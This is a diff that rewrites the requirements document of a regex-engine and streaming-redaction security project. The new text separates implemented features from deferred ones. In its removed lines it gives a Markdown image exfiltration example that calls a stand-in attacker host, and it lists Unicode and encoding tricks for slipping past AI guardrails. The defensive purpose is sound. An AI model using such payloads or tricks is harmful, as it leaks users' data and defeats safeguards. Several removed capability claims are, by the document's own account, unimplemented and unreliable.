@@ -1,75 +1,106 @@
-# AutomataGuard v2 — Project Research Document (PRD)
+# AutomataGuard v2 — Project Requirements and Truth Status
 
-**Event:** KUG Pune Secret Santa Hackathon (Deadline: Jan 1, 2027, 11:59 PM IST)  
-**Category:** Open Innovation — Developer Security, Formal Automata & AI Streaming DLP  
-**Build-Your-Own-X Core:** Hand-authored TypeScript Regular Expression Compiler (Thompson NFA, Minterm-Compressed Lazy-DFA, Spencer Backtracking VM, IDA/EDA Ambiguity Analyzer, RegexScalpel AST Auto-Repairer, Hopcroft Equivalence Prover, and Pushdown Streaming JSON/MCP Lexer)
+**Event:** KUG Pune Secret Santa Hackathon
+**Category:** Open Innovation — Developer Security, Formal Automata, and AI Streaming DLP
+**Document status:** source-grounded v2.0 cut-line
 
----
+## 1. Status contract
 
-## 1. Problem Statement
+This PRD uses explicit labels so a feature is not mistaken for a completed runtime capability:
 
-Modern web and AI agent pipelines fail at two tightly coupled regular-language boundaries:
+- **Implemented & verified:** present in source and exercised by the repository’s Vitest suite or a documented executable check.
+- **Implemented; scoped:** present, but with the stated input, integration, or parity limitation.
+- **Deferred / non-goal:** intentionally not built in v2.0; a type name or fixture expectation is not evidence of implementation.
+- **External research / unverified:** motivating background only; it is not a repository benchmark or a claim about a competitor’s current product.
 
-1. **Catastrophic Backtracking (ReDoS) in Single-Threaded Runtimes:** JavaScript (`V8`), Python `re`, and PHP evaluate regexes with Spencer backtracking engines. Untrusted or poorly structured patterns exhibit polynomial ($O(n^k)$) or exponential ($O(2^n)$) backtracking, stalling single-threaded Node.js/edge isolates. Static tools (`recheck`, `CodeQL`) flag vulnerable patterns offline but neither auto-repair them with equivalence proofs nor execute them safely inline.
-2. **Broken Streaming PII & Secret Redaction in LLM/MCP Pipelines:**
-   - **Split-chunk leakage:** Naive per-chunk regex scanning misses 100% of secrets split across Server-Sent Events (SSE) token boundaries.
-   - **Blind holdback TTFT tax:** Existing 2026 JS streaming redactors (`sether`, `guards-md`) fix split chunks by holding a blind 256-character tail buffer, adding 640–2,133 ms to Time-to-First-Token (TTFT) at 30–100 tok/s and stalling short replies completely until stream close.
-   - **Parser differentials & exfiltration:** Commercial guardrails are bypassed by invisible Unicode Tags (`U+E0000–U+E007F`), stacked Variation Selectors, multi-layer Base64, split `\uXXXX` JSON escapes, and zero-click Markdown image exfiltration (`![ok](https://evil.tld/?d=[AADHAAR_1])`).
-   - **India KYC & Indic script blind spots:** Lightweight browser NER (`Rampart`) drops to ~6% recall on Hindi, while naive zero-width stripping breaks valid Devanagari/Bengali/Malayalam `Virama + ZWNJ/ZWJ` orthography.
+The executable command reference is in [`USAGE.md`](./USAGE.md), and the per-file API contract is in [`TECHNICAL_REFERENCE.md`](./TECHNICAL_REFERENCE.md).
 
----
+## 2. Problem statement
 
-## 2. Competitor Research & Exploitable Gaps
+Untrusted patterns and streams cross the same two boundaries:
 
-| Competitor | Approach | Key Strength | Structural Limitation AutomataGuard v2 Solves |
-| --- | --- | --- | --- |
-| **Sether / GUARDS.md** | TS/Go regex + 256-byte tail holdback | Fast local deterministic guards; MCP boundary framing | Blind 256-char holdback stalls TTFT; native JS `RegExp` unsafe for custom rules; JSON-mode SSE restore breaks on unescaped quotes (`sether`) |
-| **openredaction / Piilite** | Local JS regex packs + India KYC (`Piilite`) | Zero-dep India KYC coverage + bare-name propagation | Native backtracking `RegExp`; no ReDoS proof/repair; no Unicode Tag/ContextJ/recursive-decode defense; no signed audit |
-| **recheck / RE2 / RE#** | Static ReDoS linter (`recheck`); linear engines (`RE2`, `RE#`) | Proven linear matching (`RE2`, `RE#`); attack synthesis (`recheck`) | `recheck` cannot auto-repair or stream; `RE2` forbids lookarounds & hides DFA prefix states; `RE#` is .NET-only |
-| **Betterleaks / TruffleHog** | Go repo scanners (BPE token efficiency / API verification) | High secret recall via BPE token efficiency (`Betterleaks`) | Repo/batch scanners only; not reversible LLM/MCP stream proxies; low-confidence tier flags git SHAs without allowlists |
-| **Presidio / Bifrost / Future AGI / Skyflow** | Server sidecars, gateways, commercial vaults | Contextual NER; enterprise policy engines | Exceed Cloudflare Free 10 ms CPU / 128 MB RAM caps; send raw PII across network hops; commercial lock-in |
+1. **Regex execution on a single-threaded runtime.** Backtracking engines can exhibit catastrophic behavior on adversarial patterns, while native regex use conflicts with this project’s zero-native-`RegExp` core invariant.
+2. **Incremental sensitive-data handling.** A detector that only sees one chunk can miss a value split across stream boundaries. A fixed tail buffer can delay safe prose, and token restoration can create JSON or Markdown exfiltration paths.
 
----
+AutomataGuard v2 explores a custom automaton engine, mathematical validators, incremental candidate buffering, and Web Crypto evidence artifacts. The problem statement is motivation; the implementation status is defined below.
 
-## 3. Product Architecture: Split-Plane, Five-Boundary Design
+## 3. Implemented & verified in v2.0
 
-AutomataGuard v2 enforces redaction across all five agentic boundaries (`input`, `tool_call`, `tool_output`, `stream_output`, `memory_write`) using a **zero-cost Split-Plane architecture**:
+| Capability | Verified implementation | Executable evidence |
+| --- | --- | --- |
+| Regex AST and static rejection | [`parser.ts`](../packages/core/src/regex/parser.ts) parses the supported AST and returns `BACKREFERENCE_UNSUPPORTED`, `NESTED_LOOKAROUND_UNSUPPORTED`, `AST_DEPTH_EXCEEDED`, or `SYNTAX_ERROR` | [`automata.test.ts`](../tests/core/automata.test.ts), [`parser.test.ts`](../tests/core/parser.test.ts) |
+| Unicode minterms, Thompson NFA, PikeVM, bounded Lazy-DFA | [`minterms.ts`](../packages/core/src/regex/minterms.ts), [`nfa.ts`](../packages/core/src/regex/nfa.ts), [`lazy-dfa.ts`](../packages/core/src/regex/lazy-dfa.ts), [`compiler.ts`](../packages/core/src/regex/compiler.ts) | [`minterms.test.ts`](../tests/core/minterms.test.ts), [`nfa.test.ts`](../tests/core/nfa.test.ts), [`lazy-dfa.test.ts`](../tests/core/lazy-dfa.test.ts), [`automata.test.ts`](../tests/core/automata.test.ts) |
+| ReDoS demonstration, repair, and equivalence proofs | [`spencer-vm.ts`](../packages/core/src/regex/spencer-vm.ts), [`redos.ts`](../packages/core/src/regex/redos.ts), [`repair.ts`](../packages/core/src/regex/repair.ts), [`hopcroft.ts`](../packages/core/src/regex/hopcroft.ts) | [`redos-and-proofs.test.ts`](../tests/core/redos-and-proofs.test.ts), [`formal-proof-witnesses.test.ts`](../tests/witnesses/formal-proof-witnesses.test.ts) |
+| Mathematical validators and suppression heuristics | Verhoeff, Mod-36 GSTIN, Luhn, Mod-97 IBAN, SSN/PAN structure, UUID/SHA/SRI/semver/example-key allowlist, and the heuristic morpheme/entropy scorer in [`checksums.ts`](../packages/core/src/detectors/checksums.ts), [`allowlist.ts`](../packages/core/src/detectors/allowlist.ts), and [`bpe.ts`](../packages/core/src/detectors/bpe.ts) | [`validators-bpe.test.ts`](../tests/core/validators-bpe.test.ts), [`shadow-and-detectors.test.ts`](../tests/core/shadow-and-detectors.test.ts), [`discriminating-witnesses.test.ts`](../tests/witnesses/discriminating-witnesses.test.ts) |
+| Incremental redaction and protocol guards | [`redactor.ts`](../packages/core/src/stream/redactor.ts), [`json-lexer.ts`](../packages/core/src/stream/json-lexer.ts), and [`markdown-guard.ts`](../packages/core/src/stream/markdown-guard.ts) | [`stream-redactor.test.ts`](../tests/core/stream-redactor.test.ts), [`stream-and-guards.test.ts`](../tests/core/stream-and-guards.test.ts), [`zero-idle-boundary.test.ts`](../tests/core/zero-idle-boundary.test.ts) |
+| Shadow projection and bounded decoding | [`shadow.ts`](../packages/core/src/canonical/shadow.ts) and [`decoder.ts`](../packages/core/src/canonical/decoder.ts), with the scope limits documented in the technical reference | [`shadow-and-detectors.test.ts`](../tests/core/shadow-and-detectors.test.ts) |
+| Ephemeral AEAD, signed audit chain, and SARIF | [`aead.ts`](../packages/core/src/vault/aead.ts), [`audit.ts`](../packages/core/src/vault/audit.ts), and [`exporter.ts`](../packages/core/src/sarif/exporter.ts) | [`vault-and-audit.test.ts`](../tests/core/vault-and-audit.test.ts) |
+| Worker routes and provider allowlist | [`packages/worker/src/index.ts`](../packages/worker/src/index.ts) implements health, mock SSE, hardcoded-provider proxying, redaction/detokenization/MCP helpers, and audit/SARIF routes; body cap is 256 KiB | [`worker.test.ts`](../tests/core/worker.test.ts) |
+| Root verification and benchmark tooling | [`verify-no-regexp.mjs`](../scripts/verify-no-regexp.mjs) and [`bench.ts`](../scripts/bench.ts) | Commands in [`USAGE.md`](./USAGE.md#6-atomic-evaluator-verification-playbook) |
 
-- **Edge Plane (Cloudflare Workers Free — <0.4 ms/chunk, <12 MB RAM target):**
-  - **Tier 0 (Custom Formal Automata Core):** Hand-written regex parser, Thompson NFA, minterm-compressed Lazy-DFA (8,192-state LRU cap with PikeVM fallback), normalized `(?<=R1)R2(?=R3)` lookarounds, and **DFA-state-guided 0-char idle streaming holdback**.
-  - **Adversarial Shadow Canonicalizer:** Fixed-point Unicode Tag/Variation Selector stripping, **RFC 5892 ContextJ** preservation for Indic Virama joiners, UTS #39 confusable skeleton projection (with exact `shadowToOrig` offset mapping), and bounded depth-3 recursive Base64/Hex/percent decoding.
-  - **Mathematical Validators & Subword BPE Scorer:** Verhoeff checksum (12-digit Aadhaar / 16-digit VID), Mod-36 GSTIN, Luhn + IIN payment cards, ISO 7064 Mod-97 IBAN, compact 4,096-entry subword BPE token-efficiency scorer, and deterministic git-SHA/UUID/SRI allowlist.
-  - **Pushdown Streaming JSON/MCP Lexer:** Handles split `\uXXXX` escapes, re-escapes restored secrets inside JSON strings, and enforces default-deny MCP tool-call token provenance.
-  - **Tier 1 Contextual Fusion:** Lightweight Indian/Devanagari honorific + lexicon contextual scorer and session bare-name coreference propagation.
-- **Client Plane (Browser SPA + Web Crypto — Raw PII Never Leaves Device Unredacted):**
-  - **ReDoS Proof Lab:** Product-NFA IDA/EDA cycle detector, minimal pump-string synthesizer, live Spencer VM vs. Lazy-DFA step race, RegexScalpel AST auto-repair, and Hopcroft DFA symmetric-difference equivalence prover.
-  - **Context-Aware AEAD Detokenizer & Exfiltration Firewall:** Ephemeral non-extractable `AES-256-GCM` vault (`AAD`-bound per session/boundary/entity) that hydrates tokens in safe prose while blocking token hydration inside Markdown image/link URLs and HTML attributes.
-  - **Tamper-Evident Audit Ledger:** Native Web Crypto `Ed25519` hash-chained receipt log (zero raw PII stored) with 1-click tamper verification and **OASIS SARIF 2.1.0** export.
-  - **Thin Kotlin/JVM SDK (`sdk/kotlin/`):** Zero-dependency Ktor-ready wrapper validated against shared JSON conformance vectors.
-  - **Timeboxed Optional Tier 2:** Lazy-loaded browser Web Worker (`Rampart` 14.7 MB Q4 ONNX) with a mandatory WebGPU-to-WASM canary self-test (strictly cut-lined if schedule tightens).
+The current root baseline is **169 tests across 15 test files**. The recorded local benchmark reports **40/40** batch-versus-one-code-point output equality for [`eval-40.json`](../tests/fixtures/eval-40.json) and **0 characters held** for its safe-prose case. These are measured local results, not a universal detection guarantee or an edge-performance benchmark.
 
----
+## 4. Implemented; scoped
 
-## 4. Security & Privacy Controls
+### 4.1 Core engine
 
-1. **Zero SSRF Surface:** Cloudflare Worker accepts only hardcoded upstream provider IDs (`mock-sse`, `openai`, `anthropic`, `gemini`, `openrouter`) with `redirect: "manual"`—never arbitrary user URLs.
-2. **Fail-Closed Framing:** Malformed JSON-RPC frames, decode-budget exhaustion (>4x expansion or >16 KB), or AST depth >64 abort cleanly with HTTP 422 and zero raw payload reflection.
-3. **Strict CSP & Zero-Click Defense:** `default-src 'self'; img-src 'self' data:; connect-src 'self'; script-src 'self' 'wasm-unsafe-eval'`.
-4. **No Raw PII in Logs or SARIF:** All audit entries store only keyed `HMAC-SHA-256` blinded fingerprints.
+The public compiler uses a Lazy-DFA with an `8192`-state cap and a PikeVM fallback in `StepperAutomaton.test()`. Direct `LazyDFA.test()` does not perform that fallback, and there is no LRU eviction. `matchAll()` uses PikeVM search and has quadratic worst-case behavior; it is not a leftmost-longest JavaScript-regex compatibility layer. `caseInsensitive` is declared in `CompileOptions` but is not implemented.
 
----
+The Spencer VM is intentionally an educational, step-counted backtracking simulator. It does not model lookaround or intersection nodes. ReDoS analysis and Hopcroft proofs have explicit caps and known assertion/anchor scope limitations; see [`TECHNICAL_REFERENCE.md`](./TECHNICAL_REFERENCE.md#2-regex-modules).
 
-## 5. Honest Limitations & Non-Goals
+### 4.2 Detectors and fixtures
 
-- **No backreferences (`\1`):** Rejected statically because REwBs are NP-complete; prevents silent backtracking fallback.
-- **Non-Latin contextual ceiling:** Pure Tier 0 + Tier 1 lexicons/rules mitigate (but do not eliminate) unseen non-Latin free-text names and quasi-identifier inference (e.g., rare diagnosis + PIN code).
-- **Complement to IAM:** Inline redaction does not replace provider zero-retention agreements or backend access control.
+[`BUILTIN_RULES`](../packages/core/src/detectors/ruleset.ts) contains **16** rules. It does not contain dedicated `IN_MOBILE`, `US_SSN`, `GENERIC_SECRET`, or `AADHAAR_VID` rules. The BPE module is a heuristic morpheme/entropy scorer, not a trained 4096-entry BPE model, and there is no IIN issuer validation.
 
----
+[`eval-40.json`](../tests/fixtures/eval-40.json) contains 40 cases. The TypeScript suite uses its M1 entries for chunk-invariance checks; its rich M2/M3 expectation fields are not all asserted. The formal-proof fixture is separately and directly asserted.
 
-## 6. Success Metrics & 90-Second Demo Acceptance
+### 4.3 Streaming and evidence
 
-- **100% catch rate** across 1-byte SSE splits with **0 characters held in idle DFA state**.
-- **100% preservation** of Devanagari `क्‌ष` (`Virama + ZWNJ`) and benign git commit SHAs / UUIDs.
-- **100% block rate** on zero-click Markdown image exfiltration (`![ok](https://evil.tld/?d=[AADHAAR_1])`).
-- **Deterministic Hopcroft proof** on repaired ReDoS regexes and **1-byte tamper detection** on `Ed25519` audit chains.
+The redactor has a `4096`-character active-candidate cap and a `96`-character context window. It does not integrate the canonicalizer, recursive decoder, or BPE scorer into its detection path, and its `shadowAlerts` field is currently empty. The JSON lexer is a framing helper, not a complete JSON parser or MCP provenance enforcer. The Markdown guard is not a full CommonMark parser.
+
+The AEAD vault and audit ledger use Web Crypto primitives. The Worker’s ledger is module-global, `/v1/redact` currently stores the placeholder token as `blindedFingerprint`, and the redaction response includes `originalValue`. Callers must treat those responses and the ledger as sensitive implementation artifacts, not a completed multi-tenant privacy boundary.
+
+### 4.4 Kotlin/JVM SDK
+
+[`AutomataGuard.kt`](../sdk/kotlin/src/main/kotlin/dev/automataguard/AutomataGuard.kt) provides local validators, ContextJ sanitization, a limited prefix-buffering `redactStream`, and an HTTP/SSE helper. It does not implement the TypeScript DFA/BPE engine or secret/API-key detection. [`ConformanceTest.kt`](../sdk/kotlin/src/test/kotlin/dev/automataguard/ConformanceTest.kt) is present, but Kotlin compilation/execution was not verified in the documentation audit environment because `kotlinc` was unavailable. The optional Ktor example is likewise not a root CI-verified artifact.
+
+## 5. Security and privacy controls: actual status
+
+| Control | Status and boundary |
+| --- | --- |
+| No native `RegExp` in core | **Implemented & verified** by `npm run verify:no-regexp` across `packages/core/src`; it does not cover Kotlin, Worker, UI, or scripts |
+| Hardcoded provider allowlist | **Implemented & verified** in the Worker; provider IDs are `openai`, `anthropic`, `gemini`, `openrouter`, plus local `mock-sse`; upstream fetches use `redirect: 'manual'` |
+| Request body cap | **Implemented & verified** at `256 * 1024` bytes with `413` on overflow |
+| SPA security headers | **Implemented in static assets** by [`src/ui/public/_headers`](../src/ui/public/_headers), including `img-src 'self' data:`, `nosniff`, and `DENY`; the Worker source does not set these headers itself |
+| AES-GCM and Ed25519 primitives | **Implemented & verified** in the core vault/ledger tests; this is not a claim of persistent, authenticated, multi-tenant audit storage |
+| Raw PII handling | **Scoped:** the Worker redaction response includes `originalValue`, and its ledger currently uses the placeholder token as `blindedFingerprint`. Do not describe every Worker audit field as an HMAC blinded fingerprint |
+
+The Worker has no authentication/authorization layer and uses `Access-Control-Allow-Origin: *`. Production multi-tenant isolation, persistent audit retention, and authenticated proof-bundle access are post-hackathon hardening work.
+
+## 6. Explicit non-goals / post-hackathon scope
+
+The following are **not implemented** in v2.0 and must not be presented as shipped capabilities:
+
+- **Tier 1 contextual fusion:** no honorific/lexicon/coreference runtime module; only the `tier1-context` type literal exists.
+- **Tier 2 ONNX/Rampart/WebGPU:** intentionally deferred. No ONNX model, browser worker, or WebGPU canary is implemented; only the `tier2-onnx` type literal exists.
+- **MCP default-deny token provenance:** `McpToolPolicy` and `McpProvenanceDecision` are type declarations, not an enforced runtime policy.
+- **Complete Unicode contract:** full UTS #39 skeleton projection, BiDi stripping, `ShadowView`, and `ShadowAlert` production are not implemented. The current canonicalizer is a scoped shadow transform.
+- **Configurable decode budget:** `DecodeBudget` is a contract declaration; the decoder has hardcoded depth/size constants and no Base64URL decoder.
+- **HTTP 422 fail-closed framing:** the Worker does not implement the claimed 422 path. Its actual error statuses include `400`, `405`, `413`, `502`, and `404`.
+- **Full fixture expectation enforcement:** the M2/M3 fields in `eval-40.json` are not a complete executable conformance suite.
+- **Full Kotlin parity:** the SDK is a limited validator/streaming demonstration, not a complete port of the TypeScript engine.
+- **Production tenancy and persistence:** authentication, session-isolated ledgers, durable audit storage, and authenticated proof-bundle access remain outside v2.0.
+
+## 7. Success metrics and demo acceptance
+
+Use only metrics that have a reproducible command:
+
+- `npm test`: **169/169 tests passing across 15 files** in the recorded baseline.
+- `npm run bench`: **40/40** fixture outputs identical between batch and one-code-point streaming; **0 chars** held in the measured safe-prose case.
+- Recorded local benchmark values are preserved in [`README.md`](../README.md); they are not Cloudflare edge latency measurements.
+- [`formal-proof-vectors.json`](../tests/fixtures/formal-proof-vectors.json) supplies 12 directly asserted ReDoS/repair/equivalence vectors.
+- The live demo URL is `https://automataguard.wind-board.workers.dev`; live header and endpoint checks are commands in [`USAGE.md`](./USAGE.md#65-verify-live-csp-and-security-headers), not substitutes for the source-level tests.
+
+## 8. External research boundary
+
+Competitor names, market sizing, TTFT numbers, model sizes, and recall figures in earlier drafts were motivational research claims, not measurements performed by this repository. They are intentionally not used as acceptance evidence here. A reviewer should require a dated primary source before treating any such external claim as fact.
